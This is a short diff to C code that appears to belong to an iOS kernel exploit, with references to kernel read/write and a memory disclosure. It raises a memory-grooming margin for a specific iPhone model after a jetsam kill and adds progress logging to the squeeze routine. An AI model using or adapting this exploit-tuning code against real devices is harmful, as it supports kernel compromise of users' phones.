@@ -484,7 +484,13 @@ static double kstack_park(int n)
  * into the pageout scan, since iOS already keeps little memory free.
  * squeeze_hold() runs every groom tick and keeps the hold at that edge. */
 #define SQ_CHUNK (16u << 20)
-#define SQ_APP_MARGIN (384ull << 20)
+/* iPhone16,1 (8 GB, 24B156): filling to the old 384 MB edge let the app reach
+ * ~5.5 GiB (rpages 360734) and the kernel killed it with vm-pageshortage
+ * (JetsamEvent 2026-12-27 02:52:25) before the loop could stop.  Leave 1.5 GiB
+ * of the app's own headroom on this device class; squeeze_hold keeps the same
+ * edge.  The disclosure may take longer, hence the larger default budget in
+ * krw.m. */
+#define SQ_APP_MARGIN (1536ull << 20)
 static void **sq;
 static volatile int sq_n;
 static int sq_cap;
@@ -536,6 +542,8 @@ static size_t squeeze(void)
 	if (!(sq = calloc((size_t)sq_cap, sizeof *sq)))
 		return 0;
 	uint64_t x = 0x243F6A8885A308D3ull ^ (uint64_t)getpid();
+	printf("[*] squeeze: start avail=%zu MB, margin=%llu MB\n",
+	       avail >> 20, (unsigned long long)(SQ_APP_MARGIN >> 20));
 	while (sq_n < sq_cap && os_proc_available_memory() > SQ_APP_MARGIN + SQ_CHUNK) {
 		uint64_t *p = mmap(NULL, SQ_CHUNK, PROT_READ | PROT_WRITE,
 				   MAP_PRIVATE | MAP_ANON, -1, 0);
@@ -543,7 +551,14 @@ static size_t squeeze(void)
 			break;
 		sq_fill(p, x ^ (uint64_t)sq_n << 32);
 		sq[sq_n++] = p;
+		if ((sq_n & 31) == 0)
+			printf("[*] squeeze: held %zu MB, avail %zu MB\n",
+			       (size_t)sq_n * (SQ_CHUNK >> 20),
+			       os_proc_available_memory() >> 20);
 	}
+	printf("[*] squeeze: stop held=%zu MB avail=%zu MB chunks=%d\n",
+	       (size_t)sq_n * (SQ_CHUNK >> 20),
+	       os_proc_available_memory() >> 20, sq_n);
 	sustain_stop = 0;
 	sustain_live = !pthread_create(&sustain_tid, NULL, sustain_thread, NULL);
 	return (size_t)sq_n * (SQ_CHUNK >> 20);
